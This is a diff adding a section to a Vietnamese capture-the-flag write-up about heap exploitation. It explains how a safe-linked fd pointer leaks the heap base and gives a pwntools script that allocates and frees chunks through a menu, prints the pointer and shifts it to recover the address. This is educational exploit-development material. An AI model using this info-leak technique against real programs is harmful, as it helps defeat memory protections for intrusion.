@@ -712,6 +712,33 @@ fd = NULL ^ ( pos >> 12 )
 => fd = pos >> 12
 ```
 
+<img width="842" height="485" alt="image" src="https://github.com/user-attachments/assets/ed34c73d-92bf-41da-aef3-0f8421e000b1" />
+
+Giá trị fd có cấu trúc giống hệt heap base, chỉ có 3 bits cuối bị thiếu do đã bị dịch phải 12 bit.
+
+Nếu như leak giá trị này ra và dịch trái 12 bit thì ta sẽ có được địa chỉ heap base.
+
+- Script:
+```py
+p.sendlineafter(b'>',b'1')    #tạo 1 chunk 
+p.sendlineafter(b'>',b'1')
+p.sendlineafter(b'>',b'0')
+
+p.sendlineafter(b'>',b'1')    #tạo chunk nữa tí khai thác
+p.sendlineafter(b'>',b'1')
+p.sendlineafter(b'>',b'1')
+
+p.sendlineafter(b'>',b'2')    #free chunk đầu
+p.sendlineafter(b'>',b'0')
+
+p.sendlineafter(b'>',b'3')    #in ra fd pointer
+p.sendlineafter(b'>',b'0')
+p.recvuntil(b'name: ')
+heap_leak=u64(p.recv(5)+b'\x00'*3)
+heap_leak=heap_leak<<12      #dịch trái 12 bít
+log.info('heap leak: '+hex(heap_leak))
+```
+
 # RESULT
 
 <img width="1323" height="583" alt="image" src="https://github.com/user-attachments/assets/5f850930-e258-4d8d-a1a4-36ac1aad35d1" />
